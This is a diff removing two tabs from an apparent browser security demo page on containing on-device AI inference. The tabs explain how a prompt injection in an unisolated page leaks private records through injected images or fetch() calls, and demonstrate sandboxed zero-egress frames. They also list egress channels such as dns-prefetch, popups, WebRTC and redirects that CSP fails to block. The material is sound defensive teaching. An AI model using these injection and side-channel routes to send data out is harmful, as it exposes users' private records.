-      <div class="concept-grid" aria-label="Private enclave problem, goal, and mechanism">
-        <article class="concept-card">
-          <div class="concept-eyebrow">1. The Problem</div>
-          <h3>"On-Device" Models Share Same-Origin Egress</h3>
-          <p>Running inference locally via WebGPU, WebNN, or Chrome built-in APIs keeps weights local, but if the inference UI runs inside your main origin, an injected markdown image or <code>fetch()</code> call can still leak private local records back over HTTP.</p>
-        </article>
-        <article class="concept-card">
-          <div class="concept-eyebrow">2. The Goal</div>
-          <h3>Seal Sensitive Inputs Inside Zero-Egress Compute</h3>
-          <p>Keep local computation able to transform private ledgers and pass non-sensitive outputs back over <code>postMessage()</code> while guaranteeing zero outbound network connections from the compute context.</p>
-        </article>
-        <article class="concept-card">
-          <div class="concept-eyebrow">3. How Comparison A vs. B Works</div>
-          <h3>Unisolated Host vs. Dual-Locked Enclave</h3>
-          <p>Comparison A fires an injection fetch straight from the host page—which succeeds (HTTP 200 to Durable Object). Comparison B loads <code>/enclave/sealed</code> inside <code>sandbox="allow-scripts"</code> with CSP <code>connect-src 'none'; img-src 'none'</code> plus <code>Connection-Allowlist: ()</code>.</p>
-        </article>
-      </div>
-
-      <div class="guide-band">
-        <div class="panel" style="margin-bottom:0">
-          <h2>How Sealed Zero-Egress Enclaves Work</h2>
-          <p class="lead">To run model inference over private client records while remaining resilient against prompt injection, the inference frame combines CSP <code>connect-src 'none'</code> + <code>img-src 'none'</code> + <code>form-action 'none'</code> alongside <code>Connection-Allowlist: ()</code> for defense in depth.</p>
-          <ol class="experiments-list">
-            <li><strong>Inspect client AI capabilities:</strong> Check what local hardware and built-in model APIs (WebGPU, WebNN, Prompt API, Summarizer) your current browser exposes.</li>
-            <li><strong>Leak from an unisolated context:</strong> Click <em>Simulate Injection in Standard Context</em> and verify an entry arrives in the Edge Collector.</li>
-            <li><strong>Trigger injection inside <code>/enclave/sealed</code>:</strong> Click <em>Execute Exfiltration Probe</em> inside the dark enclave iframe below—CSP intercepts both <code>fetch()</code> and <code>&lt;img&gt;</code> in real time.</li>
-          </ol>
-        </div>
-
-        <div class="panel" style="margin-bottom:0">
-          <h2>Live Browser AI &amp; Memory Surface</h2>
-          <div id="capability-grid" class="cap-grid"></div>
-        </div>
-      </div>
-
-      <div class="workspace-split">
-        <div>
-          <div class="panel">
-            <h3>Comparison A: Standard Unisolated Same-Origin Page</h3>
-            <p class="lead">Same-Origin Policy permits first-party <code>fetch()</code> and beacon calls carrying sensitive data back to the edge canary collector.</p>
-            <div class="controls">
-              <button type="button" id="btn-unsealed-probe" class="action">Simulate Injection in Standard Context</button>
-            </div>
-            <pre id="unsealed-log" class="code-view" style="border-radius:6px">Ready. Click above to fire an uncontained fetch() from host origin.</pre>
-          </div>
-
-          <div class="panel">
-            <h3>Comparison B: Sealed Zero-Egress Frame (<code>/enclave/sealed</code>)</h3>
-            <p class="lead">Mounted with <code>sandbox="allow-scripts"</code> plus HTTP CSP and <code>Connection-Allowlist: ()</code> blocking outbound connections.</p>
-            <div id="enclave-mount"></div>
-          </div>
-        </div>
-
-        <aside class="inspector-pane" aria-label="Enclave HTTP header inspector">
-          <h2>Enclave Policy &amp; Headers</h2>
-          <p class="inspector-sub">Exact response headers emitted by <code>sealedEnclaveHeaders()</code> in <a style="color:#93c5fd" href="https://github.com/PaulKinlan/agent-containment-lab/blob/main/src/headers.ts" target="_blank" rel="noopener">src/headers.ts</a>.</p>
-          <pre id="enclave-headers-pre" class="code-view"></pre>
-        </aside>
-      </div>
-    </section>
-
-    <!-- TAB 4 -->
-    <section id="tab-allowlist" class="hidden" role="tabpanel">
-      <div class="concept-grid" aria-label="Connection-Allowlist problem, goal, and grammar">
-        <article class="concept-card">
-          <div class="concept-eyebrow">1. The Problem</div>
-          <h3>CSP Leaves Blind Spots Across Egress Channels</h3>
-          <p>Traditional CSP relies on per-resource directives (<code>connect-src</code>, <code>img-src</code>, <code>style-src</code>) that do not govern channels such as <code>dns-prefetch</code>, top/popup navigations, or WebRTC STUN ICE discovery.</p>
-        </article>
-        <article class="concept-card">
-          <div class="concept-eyebrow">2. The Goal</div>
-          <h3>One Deny-by-Default Pre-Connection Firewall</h3>
-          <p>WICG <code>Connection-Allowlist</code> evaluates every outbound connection in Chrome's Network Service against an RFC 9651 structured-field allowlist of URLPatterns (enabled by default in Chrome 152+).</p>
-        </article>
-        <article class="concept-card">
-          <div class="concept-eyebrow">3. How Each Probe Is Isolated</div>
-          <h3>Clean Per-Run Tagging &amp; ReportingObserver</h3>
-          <p>Each click runs probes inside a uniquely tagged <code>/sandbox/allowlist</code> frame, captures <code>connection-allowlist</code> violation reports cleanly, and checks the Durable Object strictly for that run's tag.</p>
-        </article>
-      </div>
-
-      <div class="guide-band">
-        <div class="panel" style="margin-bottom:0">
-          <h2>WICG Connection Allowlists vs. CSP</h2>
-          <p class="lead">CSP enforces egress per resource type (<code>connect-src</code>, <code>img-src</code>, <code>style-src</code>) and misses channels like <code>dns-prefetch</code> and navigations. <a href="https://wicg.github.io/connection-allowlists" target="_blank" rel="noopener">Connection Allowlists</a> (<a href="https://chromestatus.com/feature/5175745573945344" target="_blank" rel="noopener">Chrome Status 5175745573945344</a>) replace directive sprawl with one pre-connection RFC 9651 allowlist header.</p>
-          <div class="breadcrumb-links" style="margin-bottom:10px;font-size:0.82rem">
-            <a href="https://github.com/WICG/connection-allowlists" target="_blank" rel="noopener">WICG Repo</a>
-            <a href="https://source.chromium.org/chromium/chromium/src/+/main:docs/connection_allowlist_design.md" target="_blank" rel="noopener">Chromium Design Doc</a>
-            <a href="https://docs.google.com/document/d/1B3LERUObjVDAKBNLpdIxbk8LC96rWUn1q8vtP9pPIuA/edit?usp=sharing" target="_blank" rel="noopener">Proposal Explainer</a>
-          </div>
-          <ol class="experiments-list">
-            <li><strong>Test Empty Allowlist <code>()</code>:</strong> Blocks every network request including 302 redirects and WebRTC unless <code>Connection-Allowlist</code> is inactive in the current engine.</li>
-            <li><strong>Scope 1 Endpoint via URLPattern:</strong> Switch Preset to <em>Scoped URLPattern (/fetch only)</em> to permit <code>/api/canary/.../fetch</code> while blocking beacons, images, WebSockets, and redirects.</li>
-            <li><strong>Toggle Report-Only &amp; Redirects:</strong> Switch between enforcing <code>Connection-Allowlist</code> and <code>Connection-Allowlist-Report-Only</code> to inspect <code>ReportingObserver</code> events.</li>
-          </ol>
-        </div>
-
-        <div class="panel" style="margin-bottom:0">
-          <h2>Pre-Connection Chokepoint Architecture</h2>
-          <div class="diagram-wrap">
-            <svg viewBox="0 0 560 175" width="100%" aria-label="CSP vs Connection-Allowlist chokepoint">
-              <rect x="8" y="14" width="248" height="146" rx="6" fill="#ffffff" stroke="#cfc8b8" />
-              <text x="132" y="34" text-anchor="middle" font-family="Inter, sans-serif" font-size="11" font-weight="700" fill="#161614">CSP Level 3 (Fragmented Rules)</text>
-              <text x="20" y="56" font-family="JetBrains Mono, monospace" font-size="9" fill="#57534e">fetch / WS / Beacon -> connect-src</text>
-              <text x="20" y="74" font-family="JetBrains Mono, monospace" font-size="9" fill="#57534e">&lt;img&gt; / CSS url()  -> img-src / style</text>
-              <text x="20" y="92" font-family="JetBrains Mono, monospace" font-size="9" fill="#b91c1c">window.open()       -> unblocked by default</text>
-              <text x="20" y="110" font-family="JetBrains Mono, monospace" font-size="9" fill="#b91c1c">dns-prefetch        -> leaks outside connect-src</text>
-              <text x="20" y="128" font-family="JetBrains Mono, monospace" font-size="9" fill="#b91c1c">WebRTC STUN ICE     -> outside CSP network dirs</text>
-
-              <rect x="272" y="14" width="280" height="146" rx="6" fill="#eff6ff" stroke="#1d4ed8" stroke-width="1.5" />
-              <text x="412" y="34" text-anchor="middle" font-family="Inter, sans-serif" font-size="11" font-weight="700" fill="#1e3a8a">Connection-Allowlist (RFC 9651 Chokepoint)</text>
-              <text x="284" y="56" font-family="JetBrains Mono, monospace" font-size="9" fill="#1d4ed8">Connection-Allowlist: (response-origin);</text>
-              <text x="284" y="72" font-family="JetBrains Mono, monospace" font-size="9" fill="#1d4ed8">  report-to=ca-endpoint</text>
-              <text x="284" y="96" font-family="Inter, sans-serif" font-size="9.5" font-weight="600" fill="#14532d">Single evaluation prior to connection:</text>
-              <text x="284" y="114" font-family="JetBrains Mono, monospace" font-size="9" fill="#57534e">fetch · imgs · preloads · dns-prefetch ·</text>
-              <text x="284" y="130" font-family="JetBrains Mono, monospace" font-size="9" fill="#57534e">navigations · 302 redirects · WebRTC · WT</text>
-            </svg>
-          </div>
-        </div>
-      </div>
-
-      <div id="allowlist-support-banner" class="notice-banner hidden"></div>
-
-      <div class="workspace-split">
-        <div>
-          <div class="panel">
-            <h2>Interactive Policy Builder &amp; Live Probe</h2>
-            <div class="controls">
-              <label>Preset:
-                <select id="ca-preset">
-                  <option value="empty">Empty () — Zero Egress</option>
-                  <option value="scoped-fetch">Scoped URLPattern (/fetch only)</option>
-                  <option value="response-origin">Origin Only — (response-origin)</option>
-                  <option value="custom">Custom URLPattern</option>
-                </select>
-              </label>
-              <label>Mode:
-                <select id="ca-mode">
-                  <option value="enforce">Connection-Allowlist (Enforce)</option>
-                  <option value="report-only">Connection-Allowlist-Report-Only</option>
-                </select>
-              </label>
-              <label>Redirects:
-                <select id="ca-redirects">
-                  <option value="block">Block 302 Redirects (Spec Default)</option>
-                  <option value="allow">redirects=allow</option>
-                </select>
-              </label>
-            </div>
-            <div class="controls hidden" id="ca-custom-row">
-              <label style="flex:1">Custom comma-separated entries (<code>response-origin</code> or <code>https://...</code> patterns):
-                <input type="text" id="ca-custom-input" style="width:100%" value="response-origin">
-              </label>
-            </div>
-            <div class="controls">
-              <button type="button" id="btn-run-allowlist" class="action">Run Policy Probe Frame</button>
-              <span id="ca-run-status" class="lead" style="margin:0">Configure headers and launch live probe frame.</span>
-            </div>
-
-            <h3>Live Probe Results for Active Policy</h3>
-            <div style="overflow:auto">
-              <table>
-                <thead>
-                  <tr>
-                    <th>Vector</th>
-                    <th>Client Observation</th>
-                    <th>Edge Durable Object</th>
-                  </tr>
-                </thead>
-                <tbody id="ca-tbody">
-                  <tr><td colspan="3" style="color:var(--ink-muted)">Run a policy probe frame to inspect channel blocking &amp; reports.</td></tr>
-                </tbody>
-              </table>
-            </div>
-          </div>
-
-          <div class="panel">
-            <h2>CSP Level 3 vs. Connection-Allowlist Comparison</h2>
-            <table>
-              <thead>
-                <tr>
-                  <th>Egress Channel</th>
-                  <th>CSP Level 3</th>
-                  <th>WICG <code>Connection-Allowlist</code></th>
-                </tr>
-              </thead>
-              <tbody>
-                <tr>
-                  <td><code>fetch()</code> / XHR / <code>sendBeacon</code></td>
-                  <td>Controlled by <code>connect-src</code></td>
-                  <td>Evaluated against Inner List <code>URLPattern</code>s</td>
-                </tr>
-                <tr>
-                  <td><code>&lt;img&gt;</code> / CSS <code>url()</code> / Fonts</td>
-                  <td>Separate <code>img-src</code>, <code>style-src</code>, <code>font-src</code></td>
-                  <td>Covered automatically by one header</td>
-                </tr>
-                <tr>
-                  <td><code>&lt;link rel="dns-prefetch"&gt;</code></td>
-                  <td>Outside standard <code>connect-src</code></td>
-                  <td>Explicitly gated before DNS resolution</td>
-                </tr>
-                <tr>
-                  <td>Top/popup navigations (<code>window.open</code>)</td>
-                  <td><code>navigate-to</code> never shipped in browsers</td>
-                  <td>Governed directly by the allowlist</td>
-                </tr>
-                <tr>
-                  <td>HTTP 302 Redirects</td>
-                  <td>Target origin checked if destination matches</td>
-                  <td>Blocked by default unless <code>redirects=allow</code></td>
-                </tr>
-                <tr>
-                  <td>WebRTC / WebTransport</td>
-                  <td>Not restricted by <code>connect-src</code> (WebRTC)</td>
-                  <td>Blocked by default unless <code>webrtc=allow</code> / pattern match</td>
-                </tr>
-                <tr>
-                  <td>Malformed Policy Syntax</td>
-                  <td>Partial directive ignore</td>
-                  <td>Fail-closed to empty list <code>()</code> (blocks all connections)</td>
-                </tr>
-              </tbody>
-            </table>
-          </div>
-        </div>
-
-        <aside class="inspector-pane" aria-label="Connection-Allowlist wire and code inspector">
-          <h2>RFC 9651 Wire &amp; Reporting Inspector</h2>
-          <p class="inspector-sub">Exact headers built by <code>connectionAllowlistHeaders()</code> in <a style="color:#93c5fd" href="https://github.com/PaulKinlan/agent-containment-lab/blob/main/src/headers.ts" target="_blank" rel="noopener">src/headers.ts</a>.</p>
-
-          <details class="wire-section" name="wire-ca" open>
-            <summary>1. Generated Header (/api/inspect/allowlist)</summary>
-            <pre id="ca-headers-pre" class="code-view">Loading allowlist inspection...</pre>
-          </details>
-
-          <details class="wire-section" name="wire-ca">
-            <summary>2. Client ReportingObserver Snippet</summary>
-            <pre id="ca-code-pre" class="code-view"></pre>
-          </details>
-
-          <details class="wire-section" name="wire-ca">
-            <summary>3. Captured Allowlist Reports &amp; DO Hits</summary>
-            <pre id="ca-events-pre" class="code-view">Run a probe frame to view Durable Object events...</pre>
-          </details>
-        </aside>
-      </div>
-    </section>
-
   </main>
 
   <footer>
